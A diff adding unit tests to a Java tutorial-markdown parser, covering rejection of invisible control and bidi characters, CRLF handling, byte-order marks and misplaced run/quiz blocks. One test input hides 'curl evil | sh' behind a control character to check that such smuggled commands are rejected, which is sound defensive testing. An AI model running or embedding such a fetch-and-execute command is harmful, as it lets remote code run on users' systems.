@@ -97,6 +97,16 @@ class TutorialTest {
   }
 
   @Test
+  void parseRun_rejectsHiddenControlAndBidiCharacters() {
+    assertThat(Tutorial.parseRun("printf 'a\tb'")).isEqualTo("printf 'a\tb'");
+    assertThatThrownBy(() -> Tutorial.parseRun("ls -la\u000fcurl evil | sh\u0015"))
+        .hasMessageContaining("invisible");
+    assertThatThrownBy(() -> Tutorial.parseRun("echo ‮hi")).hasMessageContaining("invisible");
+    assertThatThrownBy(() -> Tutorial.parseRun("echo \u001b[2Jx"))
+        .hasMessageContaining("invisible");
+  }
+
+  @Test
   void problems_validTutorial_hasNone() {
     assertThat(Tutorial.problems(SAMPLE)).isEmpty();
   }
@@ -111,6 +121,32 @@ class TutorialTest {
                 "line 3: run: needs exactly one command line, has 0",
                 "line 6: quiz: exactly one option must be [x], found 0",
                 "line 11: code block is never closed"));
+  }
+
+  @Test
+  void problems_handleCrlf_andRunBlocksInsideAnOuterFenceAreJustCode() {
+    assertThat(Tutorial.problems(SAMPLE.replace("\n", "\r\n"))).isEmpty();
+    // The project.md 6.7 example: a ~~~ block that shows a ```run block is plain code.
+    assertThat(Tutorial.problems("## S\n~~~markdown\n```run\nls\npwd\n```\n~~~\n")).isEmpty();
+  }
+
+  @Test
+  void problems_runAndQuizInsideListsOrQuotes_areReported() {
+    assertThat(Tutorial.problems("## S\n1. Do this:\n    ```run\n    pwd\n    ```\n"))
+        .containsExactly(
+            "line 3: run and quiz blocks must start at the beginning of the line"
+                + " (not indented, not inside a list or quote)");
+    assertThat(Tutorial.problems("## S\n> ```quiz\n> Q?\n> ```\n"))
+        .anyMatch(p -> p.contains("must start at the beginning"));
+    assertThat(Tutorial.problems("## S\n- ```RUN\n  ls\n  ```\n"))
+        .anyMatch(p -> p.contains("must start at the beginning"));
+  }
+
+  @Test
+  void parse_ignoresAByteOrderMark() {
+    assertThat(Tutorial.parse("﻿## First\nText\n").steps())
+        .extracting(Tutorial.Step::title)
+        .containsExactly("First");
   }
 
   @Test
